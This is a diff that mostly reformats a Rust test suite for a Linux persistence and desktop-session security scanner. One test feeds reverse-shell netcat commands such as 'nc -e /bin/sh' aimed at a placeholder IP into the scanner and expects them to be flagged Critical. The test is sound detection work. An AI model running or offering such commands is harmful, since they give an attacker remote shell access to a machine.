@@ -6,9 +6,9 @@ use md5::{Digest, Md5};
 use scanner::baseline::Baseline;
 use scanner::config::Config;
 use scanner::finding::Finding;
+use scanner::modules::common::analyze_command;
 use scanner::modules::desktop_session::desktops::xfconf_properties;
 use scanner::modules::desktop_session::files::thunar_commands;
-use scanner::modules::common::analyze_command;
 use scanner::modules::filemarks::judge_capabilities;
 use scanner::modules::{Collector, ScanCtx};
 use scanner::report::Report;
@@ -44,7 +44,16 @@ fn program(root: &Path, abs: &str) {
 fn package(root: &Path, name: &str, files: &[(&str, &str)]) {
     let list: String = files.iter().map(|(path, _)| format!("{path}\n")).collect();
     write(root, &format!("/var/lib/dpkg/info/{name}.list"), list);
-    let sums: String = files.iter().map(|(path, content)| format!("{}  {}\n", Md5::digest(content.as_bytes()).iter().map(|b| format!("{b:02x}")).collect::<String>(), &path[1..])).collect();
+    let sums: String = files
+        .iter()
+        .map(|(path, content)| {
+            format!(
+                "{}  {}\n",
+                Md5::digest(content.as_bytes()).iter().map(|b| format!("{b:02x}")).collect::<String>(),
+                &path[1..]
+            )
+        })
+        .collect();
     write(root, &format!("/var/lib/dpkg/info/{name}.md5sums"), sums);
     for (path, content) in files {
         write(root, path, content);
@@ -58,7 +67,11 @@ fn package(root: &Path, name: &str, files: &[(&str, &str)]) {
 fn process(root: &Path, pid: u32, exe: &str, session: &str, desktop: &str, sockets: &[u64]) {
     let base = format!("/proc/{pid}");
     let name = exe.rsplit('/').next().expect("name");
-    write(root, &format!("{base}/stat"), format!("{pid} ({name}) S 1 {pid} {pid} 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 100 0 0\n"));
+    write(
+        root,
+        &format!("{base}/stat"),
+        format!("{pid} ({name}) S 1 {pid} {pid} 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 100 0 0\n"),
+    );
     write(root, &format!("{base}/status"), format!("Name:\t{name}\nPPid:\t1\nUid:\t1000 1000 1000 1000\n"));
     write(root, &format!("{base}/cmdline"), format!("{exe}\0"));
     write(root, &format!("{base}/environ"), format!("XDG_SESSION_TYPE={session}\0XDG_CURRENT_DESKTOP={desktop}\0"));
@@ -88,7 +101,11 @@ fn scan(root: &Path) -> Report {
 }
 
 fn found<'a>(report: &'a Report, rule: &str, about: &str) -> Vec<&'a Finding> {
-    report.findings.iter().filter(|f| f.rule == rule && (f.title.contains(about) || f.evidence.contains(about))).collect()
+    report
+        .findings
+        .iter()
+        .filter(|f| f.rule == rule && (f.title.contains(about) || f.evidence.contains(about)))
+        .collect()
 }
 
 fn one<'a>(report: &'a Report, rule: &str, about: &str) -> &'a Finding {
@@ -99,7 +116,11 @@ fn one<'a>(report: &'a Report, rule: &str, about: &str) -> &'a Finding {
 
 /// What the desktop and its settings give rise to, Medium or more.
 fn serious(report: &Report) -> Vec<&Finding> {
-    report.findings.iter().filter(|f| f.severity >= Severity::Medium && ["desktop_session", "persistence"].contains(&f.module.as_str())).collect()
+    report
+        .findings
+        .iter()
+        .filter(|f| f.severity >= Severity::Medium && ["desktop_session", "persistence"].contains(&f.module.as_str()))
+        .collect()
 }
 
 #[test]
@@ -109,7 +130,14 @@ fn ordinary_files_of_every_desktop_raise_nothing_serious() {
     machine(root);
     package(root, "openbox", &[("/usr/bin/openbox", "openbox")]);
     package(root, "x11-utils", &[("/etc/xdg/lxqt/session.conf", "[General]\nwindow_manager=openbox\n")]);
-    package(root, "extension", &[("/usr/share/gnome-shell/extensions/dock@example.org/extension.js", "// dock"), ("/usr/share/gnome-shell/extensions/dock@example.org/metadata.json", "{}")]);
+    package(
+        root,
+        "extension",
+        &[
+            ("/usr/share/gnome-shell/extensions/dock@example.org/extension.js", "// dock"),
+            ("/usr/share/gnome-shell/extensions/dock@example.org/metadata.json", "{}"),
+        ],
+    );
     // compiled while the package was installed
     write(root, "/usr/share/gnome-shell/extensions/dock@example.org/schemas/gschemas.compiled", "x");
     write(root, "/home/anna/.config/lxqt/session.conf", "[General]\nwindow_manager=openbox\n");
@@ -118,10 +146,22 @@ fn ordinary_files_of_every_desktop_raise_nothing_serious() {
     write(root, "/home/anna/.local/share/nautilus/scripts/Count", "#!/bin/sh\nwc -l \"$@\"\n");
     write(root, "/home/anna/.local/share/nemo/actions/open.nemo_action", "[Nemo Action]\nExec=xdg-open %F\n");
     write(root, "/home/anna/.local/share/kio/servicemenus/zip.desktop", "[Desktop Action zip]\nExec=ark --batch %F\n");
-    write(root, "/home/anna/.local/share/nautilus-python/extensions/menu.py", "import os\nfrom gi.repository import Nautilus\n");
-    write(root, "/home/anna/.config/mate/panel2.d/default/launchers/term.desktop", "[Desktop Entry]\nExec=mate-terminal\n");
+    write(
+        root,
+        "/home/anna/.local/share/nautilus-python/extensions/menu.py",
+        "import os\nfrom gi.repository import Nautilus\n",
+    );
+    write(
+        root,
+        "/home/anna/.config/mate/panel2.d/default/launchers/term.desktop",
+        "[Desktop Entry]\nExec=mate-terminal\n",
+    );
     write(root, "/home/anna/.config/xfce4/xfconf/xfce-perchannel-xml/xfce4-screensaver.xml", "<channel name=\"xfce4-screensaver\">\n<property name=\"lock\" type=\"empty\">\n<property name=\"enabled\" type=\"bool\" value=\"true\"/>\n</property>\n</channel>\n");
-    write(root, "/etc/dconf/db/local.d/00-defaults", "[org/cinnamon/desktop/screensaver]\nlock-enabled=true\n[apps/light-locker]\nlock-after-screensaver=uint32 5\n");
+    write(
+        root,
+        "/etc/dconf/db/local.d/00-defaults",
+        "[org/cinnamon/desktop/screensaver]\nlock-enabled=true\n[apps/light-locker]\nlock-after-screensaver=uint32 5\n",
+    );
     process(root, 30, "/usr/bin/openbox", "x11", "LXQt", &[]);
     let report = scan(root);
     assert!(serious(&report).is_empty(), "{:#?}", serious(&report));
@@ -158,7 +198,10 @@ fn the_defaults_a_desktop_copies_at_first_login_are_not_new_files() {
     write(root, copies[1].0, format!("{keys}[Meta%2BU.2]\nExec=true\n"));
     write(root, copies[3].0, format!("{lxde}@true\n"));
     let report = scan(root);
-    assert!(report.inventory.persistence_files.contains_key(copies[1].0) && report.inventory.persistence_files.contains_key(copies[3].0));
+    assert!(
+        report.inventory.persistence_files.contains_key(copies[1].0)
+            && report.inventory.persistence_files.contains_key(copies[3].0)
+    );
 }
 
 #[test]
@@ -194,7 +237,11 @@ fn a_python_extension_starts_things_by_itself_and_a_menu_action_does_not() {
     machine(&root);
     program(&root, "/home/anna/.local/bin/sync-agent");
     program(&root, "/home/anna/.local/bin/tool");
-    write(&root, "/home/anna/.local/share/nemo/actions/tool.nemo_action", "[Nemo Action]\nExec=/home/anna/.local/bin/tool %F\n");
+    write(
+        &root,
+        "/home/anna/.local/share/nemo/actions/tool.nemo_action",
+        "[Nemo Action]\nExec=/home/anna/.local/bin/tool %F\n",
+    );
     let baseline = dir.path().join("baseline.json");
     Baseline::from_report(&scan(&root)).save(&baseline).expect("save");
     let quiet = scan_with(&root, Some(baseline.clone()));
@@ -210,7 +257,11 @@ fn a_python_extension_starts_things_by_itself_and_a_menu_action_does_not() {
     write(&root, "/proc/net/tcp", "header\n   0: 0A0200C0:9C40 077100CB:46D1 01 00000000:00000000 00:00000000 00000000  1000        0 901 2 0 0\n");
     let report = scan_with(&root, Some(baseline));
     let linked = one(&report, "CORR-SAME-PROGRAM", "sync-agent");
-    assert!(linked.severity == Severity::Critical && linked.evidence.contains(&format!("starts by itself: {extension}")), "{}", linked.evidence);
+    assert!(
+        linked.severity == Severity::Critical && linked.evidence.contains(&format!("starts by itself: {extension}")),
+        "{}",
+        linked.evidence
+    );
 }
 
 #[test]
@@ -224,8 +275,16 @@ fn window_managers_start_things_where_autostart_does_not_reach() {
     }
     write(root, "/home/anna/.config/lxqt/session.conf", "[General]\nwindow_manager=/home/anna/.local/bin/agent\n");
     let report = scan(root);
-    for config in ["/home/anna/.config/sway/config", "/home/anna/.config/i3/config", "/home/anna/.config/lxqt/session.conf"] {
-        assert!(report.findings.iter().any(|f| f.severity >= Severity::High && f.evidence.contains(config) && (f.rule == "PERS-STARTS-UNOWNED" || f.evidence.contains("no package installed"))), "{config}: {:#?}", report.findings);
+    for config in
+        ["/home/anna/.config/sway/config", "/home/anna/.config/i3/config", "/home/anna/.config/lxqt/session.conf"]
+    {
+        assert!(
+            report.findings.iter().any(|f| f.severity >= Severity::High
+                && f.evidence.contains(config)
+                && (f.rule == "PERS-STARTS-UNOWNED" || f.evidence.contains("no package installed"))),
+            "{config}: {:#?}",
+            report.findings
+        );
     }
     assert_eq!(one(&report, "PERS-WINDOW-MANAGER", "session.conf").severity, Severity::High);
 }
@@ -241,7 +300,13 @@ fn every_desktops_screen_lock_that_is_off_is_said() {
     write(root, "/home/anna/.config/xfce4/xfconf/xfce-perchannel-xml/xfce4-screensaver.xml", "<channel name=\"xfce4-screensaver\">\n<property name=\"saver\" type=\"empty\">\n<property name=\"enabled\" type=\"bool\" value=\"false\"/>\n</property>\n</channel>\n");
     write(root, "/home/anna/.config/autostart/light-locker.desktop", "[Desktop Entry]\nHidden=true\n");
     let report = scan(root);
-    for part in ["org/cinnamon", "org/mate/screensaver", "apps/light-locker/lock-after-screensaver", "/saver/enabled = false", "autostart/light-locker.desktop"] {
+    for part in [
+        "org/cinnamon",
+        "org/mate/screensaver",
+        "apps/light-locker/lock-after-screensaver",
+        "/saver/enabled = false",
+        "autostart/light-locker.desktop",
+    ] {
         assert_eq!(one(&report, "PERS-SCREEN-LOCK", part).severity, Severity::Low, "{part}");
     }
     assert!(one(&report, "PERS-SCREEN-LOCK", "org/mate/screensaver").title.starts_with("[mate]"));
@@ -292,9 +357,14 @@ fn shell_add_ons_of_ones_own_weigh_more_when_they_are_new() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path().join("root");
     machine(&root);
-    let add = |shell: &str, id: &str| write(&root, &format!("/home/anna/.local/share/{shell}/{id}/metadata.json"), "{}");
+    let add =
+        |shell: &str, id: &str| write(&root, &format!("/home/anna/.local/share/{shell}/{id}/metadata.json"), "{}");
     add("gnome-shell/extensions", "old@example.org");
-    write(&root, "/home/anna/.config/dconf/user", dconf(&[("/org/gnome/shell/enabled-extensions", &["old@example.org"])]));
+    write(
+        &root,
+        "/home/anna/.config/dconf/user",
+        dconf(&[("/org/gnome/shell/enabled-extensions", &["old@example.org"])]),
+    );
     let first = scan(&root);
     assert_eq!(one(&first, "PERS-GNOME-EXTENSION", "old@example.org").severity, Severity::Info);
     let baseline = dir.path().join("baseline.json");
@@ -304,16 +374,32 @@ fn shell_add_ons_of_ones_own_weigh_more_when_they_are_new() {
     add("gnome-shell/extensions", "new@example.org");
     add("cinnamon/applets", "menu@example.org");
     add("cinnamon/extensions", "effects@example.org");
-    write(&root, "/home/anna/.config/dconf/user", dconf(&[
-        ("/org/gnome/shell/enabled-extensions", &["old@example.org", "new@example.org"]),
-        ("/org/cinnamon/enabled-applets", &["panel1:left:0:menu@example.org:1", "panel1:left:1:installed@cinnamon.org:2"]),
-        ("/org/cinnamon/enabled-extensions", &["effects@example.org"]),
-    ]));
+    write(
+        &root,
+        "/home/anna/.config/dconf/user",
+        dconf(&[
+            ("/org/gnome/shell/enabled-extensions", &["old@example.org", "new@example.org"]),
+            (
+                "/org/cinnamon/enabled-applets",
+                &["panel1:left:0:menu@example.org:1", "panel1:left:1:installed@cinnamon.org:2"],
+            ),
+            ("/org/cinnamon/enabled-extensions", &["effects@example.org"]),
+        ]),
+    );
     let report = scan_with(&root, Some(baseline));
     let gnome = one(&report, "PERS-GNOME-EXTENSION", "new@example.org");
-    assert!(gnome.severity == Severity::Medium && gnome.evidence.contains("added since the baseline: extension new@example.org"), "{gnome:?}");
+    assert!(
+        gnome.severity == Severity::Medium
+            && gnome.evidence.contains("added since the baseline: extension new@example.org"),
+        "{gnome:?}"
+    );
     let cinnamon = one(&report, "PERS-CINNAMON-ADDON", "menu@example.org");
-    assert!(cinnamon.severity == Severity::Medium && cinnamon.evidence.contains("extension effects@example.org") && !cinnamon.evidence.contains("installed@cinnamon.org"), "{cinnamon:?}");
+    assert!(
+        cinnamon.severity == Severity::Medium
+            && cinnamon.evidence.contains("extension effects@example.org")
+            && !cinnamon.evidence.contains("installed@cinnamon.org"),
+        "{cinnamon:?}"
+    );
 }
 
 #[test]
@@ -377,7 +463,15 @@ fn names_and_rights_that_debians_own_programs_have_are_no_news() {
     package(root, "suckless-tools", &[("/usr/bin/slock", "slock")]);
     let judge = || {
         let (cfg, sys) = (Config::default(), SysRoot::new(root));
-        let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: Vec::new() };
+        let ctx = ScanCtx {
+            sys: &sys,
+            cfg: &cfg,
+            deep_pid_scan: false,
+            wallet_watch_secs: 0,
+            privileged: true,
+            processes: &[],
+            accounts: Vec::new(),
+        };
         let mut col = Collector::default();
         judge_capabilities(&ctx, "/usr/bin/slock", &["cap_dac_override", "cap_sys_resource"], "", &mut col);
         judge_capabilities(&ctx, "/usr/bin/slock", &["cap_setuid"], "", &mut col);
@@ -392,10 +486,17 @@ fn names_and_rights_that_debians_own_programs_have_are_no_news() {
 #[test]
 fn netcat_is_judged_by_its_own_options() {
     let cfg = Config::default();
-    let critical = |command: &str| analyze_command(command, &cfg).iter().any(|issue| issue.severity == Severity::Critical);
+    let critical =
+        |command: &str| analyze_command(command, &cfg).iter().any(|issue| issue.severity == Severity::Critical);
     // cloud-init's units, as Debian ships them: the -c is the shell's
     assert!(!critical("sh -c 'echo \"start\" | nc -Uu -W1 /run/cloud-init/share/config.sock -s /run/cloud-init/share/config-return.sock | sh'"));
-    for command in ["nc -e /bin/sh 203.0.113.9 4444", "sh -c 'nc 203.0.113.9 4444 -e /bin/sh'", "/usr/bin/ncat --sh-exec bash 203.0.113.9 4444", "nc -lvpe /bin/sh 4444", "nc.traditional -c bash 203.0.113.9 4444"] {
+    for command in [
+        "nc -e /bin/sh 203.0.113.9 4444",
+        "sh -c 'nc 203.0.113.9 4444 -e /bin/sh'",
+        "/usr/bin/ncat --sh-exec bash 203.0.113.9 4444",
+        "nc -lvpe /bin/sh 4444",
+        "nc.traditional -c bash 203.0.113.9 4444",
+    ] {
         assert!(critical(command), "{command}");
     }
 }
